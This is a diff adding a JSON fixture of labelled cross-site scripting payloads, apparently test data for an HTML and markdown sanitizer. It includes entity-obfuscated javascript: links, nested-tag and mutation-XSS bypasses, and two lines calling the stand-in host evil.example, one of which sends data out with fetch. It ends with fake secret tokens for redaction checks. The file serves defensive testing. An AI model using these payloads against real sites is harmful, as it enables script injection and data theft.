@@ -1,0 +1,137 @@
+[
+  {
+    "label": "inline-script-tag",
+    "payload": "<script>alert(1)</script>"
+  },
+  {
+    "label": "external-script-tag",
+    "payload": "<script src=\"https://evil.example/xss.js\"></script>"
+  },
+  {
+    "label": "img-onerror-unquoted",
+    "payload": "<img src=x onerror=alert(1)>"
+  },
+  {
+    "label": "img-onerror-quoted",
+    "payload": "<img src=\"x\" onerror=\"fetch('https://evil.example/steal')\">"
+  },
+  {
+    "label": "svg-onload",
+    "payload": "<svg onload=alert(1)><circle cx=\"10\" cy=\"10\" r=\"5\"/></svg>"
+  },
+  {
+    "label": "svg-embedded-script",
+    "payload": "<svg><script>alert(1)</script></svg>"
+  },
+  {
+    "label": "iframe-srcdoc",
+    "payload": "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>"
+  },
+  {
+    "label": "iframe-javascript-src",
+    "payload": "<iframe src=\"javascript:alert(1)\"></iframe>"
+  },
+  {
+    "label": "anchor-javascript-uri",
+    "payload": "<a href=\"javascript:alert(1)\">click me</a>"
+  },
+  {
+    "label": "markdown-javascript-link",
+    "payload": "[click me](javascript:alert(1))"
+  },
+  {
+    "label": "markdown-data-html-link",
+    "payload": "[open](data:text/html,<script>alert(1)</script>)"
+  },
+  {
+    "label": "anchor-data-base64",
+    "payload": "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">b64</a>"
+  },
+  {
+    "label": "anchor-vbscript",
+    "payload": "<a href=\"vbscript:msgbox(1)\">vb</a>"
+  },
+  {
+    "label": "mathml-xlink-javascript",
+    "payload": "<math><mi xlink:href=\"javascript:alert(1)\">click</mi></math>"
+  },
+  {
+    "label": "mathml-mutation-xss",
+    "payload": "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=1 onerror=alert(1)>\">"
+  },
+  {
+    "label": "style-tag-javascript-url",
+    "payload": "<style>body{background:url(javascript:alert(1))}</style>"
+  },
+  {
+    "label": "inline-style-expression",
+    "payload": "<div style=\"width:expression(alert(1))\">styled</div>"
+  },
+  {
+    "label": "html-entity-hex-javascript",
+    "payload": "<a href=\"&#x6a;avascript:alert(1)\">hex-obf</a>"
+  },
+  {
+    "label": "html-entity-dec-javascript",
+    "payload": "<a href=\"&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;:alert(1)\">dec-obf</a>"
+  },
+  {
+    "label": "html-entity-padded-hex-javascript",
+    "payload": "<a href=\"&#x000006A;avascript:alert(1)\">padded-hex</a>"
+  },
+  {
+    "label": "control-char-tab-javascript",
+    "payload": "<a href=\"java&#x09;script:alert(1)\">tab-js</a>"
+  },
+  {
+    "label": "nested-script-tag",
+    "payload": "<scr<script>ipt>alert(1)</scr</script>ipt>"
+  },
+  {
+    "label": "double-nested-script-tag",
+    "payload": "<<script>script>alert(1)<</script>/script>"
+  },
+  {
+    "label": "body-onload",
+    "payload": "<body onload=alert(1)>hello</body>"
+  },
+  {
+    "label": "input-onfocus-autofocus",
+    "payload": "<input onfocus=alert(1) autofocus>"
+  },
+  {
+    "label": "form-javascript-action",
+    "payload": "<form action=\"javascript:alert(1)\"><input type=\"submit\"></form>"
+  },
+  {
+    "label": "object-data-html",
+    "payload": "<object data=\"data:text/html,<script>alert(1)</script>\"></object>"
+  },
+  {
+    "label": "embed-javascript",
+    "payload": "<embed src=\"javascript:alert(1)\">"
+  },
+  {
+    "label": "details-ontoggle",
+    "payload": "<details open ontoggle=\"alert(1)\"><summary>open</summary>body</details>"
+  },
+  {
+    "label": "video-source-onerror",
+    "payload": "<video><source onerror=\"alert(1)\"></video>"
+  },
+  {
+    "label": "secret-sk-live",
+    "payload": "Leak attempt: sk-live-secret123",
+    "secretToken": "sk-live-secret123"
+  },
+  {
+    "label": "secret-ghp",
+    "payload": "GitHub token: ghp_secret123",
+    "secretToken": "ghp_secret123"
+  },
+  {
+    "label": "secret-aws-akia",
+    "payload": "AWS key: AKIAIOSFODNN7EXAMPLE",
+    "secretToken": "AKIAIOSFODNN7EXAMPLE"
+  }
+]
